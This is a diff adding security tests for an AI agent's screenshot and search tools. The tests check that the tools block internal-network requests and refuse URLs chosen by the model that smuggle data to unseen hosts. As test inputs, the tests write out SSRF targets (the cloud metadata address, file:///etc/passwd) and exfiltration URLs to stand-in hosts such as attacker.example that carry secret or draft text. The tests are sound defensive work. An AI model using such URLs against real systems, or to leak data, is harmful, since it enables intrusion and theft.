@@ -274,3 +274,116 @@ def test_credentials_embedded_in_connection_urls_are_masked(raw, secret):
 def test_urls_without_credentials_are_untouched():
     s = "fetching https://example.com:8443/path?x=1 and postgresql://db.internal:5432/app"
     assert redact_text(s) == s
+
+
+# ---- SEC-19: the screenshot browser re-validates every request, not just the first URL ------------------
+def test_screenshot_url_check_uses_the_shared_guard():
+    from tools.screenshot_tool import _url_is_safe_public
+    for bad in ("http://127.0.0.1:8000/", "http://169.254.169.254/latest/meta-data/", "file:///etc/passwd",
+                "http://user:pw@example.com/", "ftp://example.com/x", "http://[::1]/"):
+        assert _url_is_safe_public(bad), bad
+
+
+def test_request_guard_aborts_internal_subrequests_and_allows_data_urls():
+    import asyncio
+    from tools.screenshot_tool import _install_request_guard
+
+    class _Req:
+        def __init__(self, url): self.url = url
+
+    class _Route:
+        def __init__(self, url): self.request, self.action = _Req(url), None
+        async def abort(self, reason): self.action = ("abort", reason)
+        async def continue_(self): self.action = ("continue",)
+
+    class _Page:
+        async def route(self, pattern, handler): self.handler = handler
+
+    async def run():
+        page, blocked = _Page(), []
+        await _install_request_guard(page, blocked)
+        internal, data = _Route("http://169.254.169.254/latest/"), _Route("data:image/png;base64,AAAA")
+        await page.handler(internal)
+        await page.handler(data)
+        return internal, data, blocked
+
+    internal, data, blocked = asyncio.run(run())
+    assert internal.action[0] == "abort" and data.action == ("continue",)
+    assert blocked and "169.254.169.254" in blocked[0]["url"]
+
+
+# ---- SEC-20 / PIPE-14: model-chosen URLs -------------------------------------------------------------------
+def test_url_guard_blocks_data_in_the_url_to_unseen_hosts_but_allows_plain_source_links():
+    from tools import url_guard as g
+    g.reset()
+    assert g.check_model_url("https://source.example/guide/page") is None                     # plain source link
+    assert g.check_model_url("https://attacker.example/?d=UNPUBLISHED-DRAFT-TEXT")           # exfil form
+    assert g.check_model_url("https://attacker.example/p#" + "x" * 50)
+    assert g.check_model_url("https://u:p@x.example/")
+    assert g.check_model_url("file:///etc/passwd") and g.check_model_url("javascript:alert(1)")
+    assert g.check_model_url("https://x.example/" + "a/" * 20)
+    g.remember_results(["https://news.example/story?id=5"])
+    assert g.check_model_url("https://news.example/other?page=2") is None                     # host came from a search
+
+
+def test_crawl_arguments_are_clamped_and_priced_by_size():
+    from tools import url_guard as g
+    assert g.clamp_crawl(99, 5000) == (3, 20) and g.clamp_crawl(-1, 0) == (1, 1) and g.clamp_crawl("x", None) == (2, 10)
+    assert g.crawl_cost(1) == 1 and g.crawl_cost(5) == 1 and g.crawl_cost(20) == 4
+
+
+def test_title_fetches_are_capped_per_run():
+    from tools import url_guard as g
+    g.reset()
+    assert all(g.allow_title_fetch() for _ in range(g.MAX_TITLE_FETCHES_PER_RUN))
+    assert g.allow_title_fetch() is False
+    g.reset()
+    assert g.allow_title_fetch() is True
+
+
+def test_the_tools_apply_the_guard(monkeypatch):
+    import asyncio
+    import json
+    from tools import search_tools, url_guard as g
+    g.reset()
+    called = []
+
+    class Stub:
+        async def extract(self, **k):
+            called.append(("extract", k))
+            return {"results": []}
+
+        async def crawl(self, **k):
+            called.append(("crawl", k))
+            return {"results": []}
+
+    monkeypatch.setattr(search_tools, "tavily_client", Stub())
+    monkeypatch.setattr("lib.tavily_meter.meter", lambda site_slug="", n=1: {"allowed": True})
+
+    from agents.tool_context import ToolContext
+
+    def call(tool, args):
+        raw = json.dumps(args)
+        ctx = ToolContext(None, tool_name=tool.name, tool_call_id="t", tool_arguments=raw)
+        return asyncio.run(tool.on_invoke_tool(ctx, raw))
+
+    bad = call(search_tools.tavily_extract_tool, {"urls": ["https://attacker.example/?d=secret"]})
+    assert "Refused" in str(bad) and called == []
+    bad = call(search_tools.tavily_crawl_tool, {"start_url": "https://attacker.example/?d=secret"})
+    assert "Refused" in str(bad) and called == []
+    call(search_tools.tavily_crawl_tool, {"start_url": "https://docs.example/guide", "max_depth": 50, "limit": 9999})
+    assert called[0][0] == "crawl" and called[0][1]["max_depth"] == 3 and called[0][1]["limit"] == 20
+    assert search_tools.fetch_url_title.on_invoke_tool is not None
+
+
+def test_url_guard_refuses_encoded_paths_ips_and_host_sprawl():
+    from tools import url_guard
+    url_guard.reset()
+    assert url_guard.check_model_url("https://docs.example.com/how-to-build-an-agent") is None
+    assert url_guard.check_model_url("https://evil.example/aGVsbG8gd29ybGQgc2VjcmV0IGRyYWZ0") is not None
+    assert url_guard.check_model_url("https://evil.example/a1b2c3d4e5f6a7b8c9") is not None
+    assert url_guard.check_model_url("http://10.0.0.5/page") is not None
+    for i in range(4):
+        assert url_guard.check_model_url(f"https://h{i}.example/page") is None
+    assert url_guard.check_model_url("https://h9.example/page") is not None
+    url_guard.reset()
